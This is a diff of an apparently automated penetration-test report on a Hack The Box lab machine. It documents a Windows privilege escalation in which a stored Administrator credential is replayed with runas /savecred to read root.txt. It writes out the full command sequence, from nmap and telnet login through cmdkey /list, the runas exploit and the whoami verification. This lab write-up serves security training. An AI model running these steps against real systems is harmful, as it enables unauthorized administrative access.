@@ -23,15 +23,17 @@
 - Interface: Telnet service on TCP/23 (interactive logon). (finding #206)
 - Account chain: access\security → access\administrator. (finding #206)
 - Weakness location: Windows Credential Manager store of security containing Target: Domain:interactive=ACCESS\Administrator, replayable by runas /savecred. (finding #206)
-- Parameters/commands: cmdkey /list, runas /savecred /user:<redacted>\Administrator "cmd /c ...". (finding #206)
+- Parameters/commands: cmdkey /list, runas /savecred /user:ACCESS\Administrator "cmd /c ...". (finding #206)
 
 ### Attack path
 
 Listed by local ARTEX finding id; each recorded finding supplies its own enumeration scope, path, and reproduction detail.
 
 **Finding #206 (high, `Windows Privilege Escalation (stored credentials)`) — Standard user access\\security can escalate to access\\administrator via a stored Administrator credential (cmdkey) using runas /savecred, reading root.txt**
+- **Enumeration / affected scope:** (1) Asset: ACCESS / 10.129.138.69 (Windows; nmap: Microsoft Windows XP telnetd, IIS 7.5, Microsoft ftpd). (2) Interface: Telnet service on TCP/23 (interactive logon). (3) Account chain: access\security → access\administrator. (4) Weakness location: Windows Credential Manager store of security containing Target: Domain:interactive=ACCESS\Administrator, replayable by runas /savecred. (5) Parameters/commands: cmdkey /list, runas /savecred /user:ACCESS\Administrator "cmd /c ...".
 - **Attack path:** On HTB host ACCESS (10.129.138.69) the standard user access\security can elevate to access\administrator without knowing any administrative password, because an Administrator credential was persisted in the user's Windows Credential Manager (cmdkey) and runas /savecred will replay it on request. The telnet session on TCP/23 for security spawned a High-Integrity-Level access\administrator process, which read C:\Users\Administrator\Desktop\root.txt.
-- **Reproduction / commands:** (1) Confirm exposure: nmap -Pn -p21,23,80 -sV 10.129.138.69 → port 23 open, Microsoft Windows XP telnetd. (2) Log in: telnet 10.129.138.69 → login: security, password: <redacted>; prompt becomes C:\Users\security>. (3) Confirm low privilege: (4) Enumerate saved credentials: cmdkey /list → entry Target: Domain:interactive=ACCESS\Administrator, Type: Domain Password, User: <redacted>\Administrator.
+- **Key reproduction steps:** (1) Confirm exposure: nmap -Pn -p21,23,80 -sV 10.129.138.69 → port 23 open, Microsoft Windows XP telnetd. (2) Log in: telnet 10.129.138.69 → login: security, password: <redacted>; prompt becomes C:\Users\security>. (3) Confirm low privilege: (4) Enumerate saved credentials: cmdkey /list → entry Target: Domain:interactive=ACCESS\Administrator, Type: Domain Password, User: ACCESS\Administrator. (5) Baseline denial: type C:\Users\Administrator\Desktop\root.txt → Access is denied. (6) Exploit: runas /savecred /user:ACCESS\Administrator "cmd /c type C:\Users\Administrator\Desktop\root.txt > C:\Users\security\Desktop\root.txt" (7) Read result: type C:\Users\security\Desktop\root.txt → <hex omitted>. (8) Verify the spawned identity: runas /savecred /user:ACCESS\Administrator "cmd /c whoami /all > C:\Users\security\Desktop\adm.txt 2>&1" then type C:\Users\security\Desktop\adm.txt → access\administrator, SID S-1-5-21-953262931-566350628-63446256-500, BUILTIN\Administrators enabled, High Mandatory Level. The Python telnet automation used for steps 2–8 is in the PoC section.
+- **Outcome / measured impact:** 1 of 1 runas /savecred attempts succeeded and produced a process running as access\administrator at Mandatory Label\High Mandatory Level (verified via whoami /all written to adm.txt). 2 of 2 flags on the box were recovered end-to-end: user.txt = <hex omitted> as security, root.txt = <hex omitted> read as Administrator. 1 of 1 baseline denial confirmed: as security, type C:\Users\Administrator\Desktop\root.txt → Access is denied., proving the successful read came from the elevated process and not from pre-existing access. Proof basis: executed live over the target's telnet service (TCP/23) from the assessment container; the raw terminal transcripts are quoted in Evidence. No HTTP traffic binding exists because the interaction is a raw telnet/TCP session (see Evidence note).
 
 ### Privilege escalation
 
@@ -44,7 +46,6 @@ Listed by local ARTEX finding id; each recorded finding supplies its own enumera
 - Saved note metadata: user flag present (accepted); root flag present (accepted). Raw flag values remain in `flags.txt`.
 - Local ARTEX task DB: `tasks.id=106` has status `done`, completed `2026-11-27T06:43:24.083865+00:00`.
 - Findings recorded for this task: 1 (finding IDs #206).
-- Measured impact recorded in finding reports: #206: 1 of 1 runas /savecred attempts succeeded and produced a process running as access\administrator at Mandatory Label\High Mandatory Level (verified via whoami /all written to adm.txt). 2 of 2 flags on the box were recovered end-to-end: user.txt = <hex omitted> as security …
 
 ### Source references
 
